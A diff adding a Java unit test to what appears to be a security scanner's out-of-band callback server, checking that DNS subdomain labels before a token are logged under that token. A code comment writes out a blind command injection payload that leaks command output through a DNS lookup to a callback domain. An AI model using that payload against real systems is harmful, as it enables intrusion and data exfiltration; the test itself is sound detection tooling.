@@ -103,6 +103,20 @@ class OobServerTest {
         }
     }
 
+    @Test
+    void dnsLabelsInFrontOfTheTokenAreRecordedUnderTheToken() throws Exception {
+        try (OobServer oob = new OobServer("oob.test.local", freeUdpPort(), freeTcpPort(), "127.0.0.1", "127.0.0.1")) {
+            oob.start();
+            String token = oob.newToken();
+            // Blind command injection: nslookup $(whoami).<token>.<domain>
+            assertTrue(dns(oob.dnsPort(), "www-data.host1." + token + ".oob.test.local").length > 12);
+            List<OobEvent> events = oob.events(token);
+            assertEquals(1, events.size());
+            assertTrue(events.get(0).detail().contains("www-data.host1." + token), events.get(0).detail());
+
+        }
+    }
+
     /** Sends an A query for {@code name} and returns the answer. */
     private static byte[] dns(int port, String name) throws Exception {
         var query = new java.io.ByteArrayOutputStream();
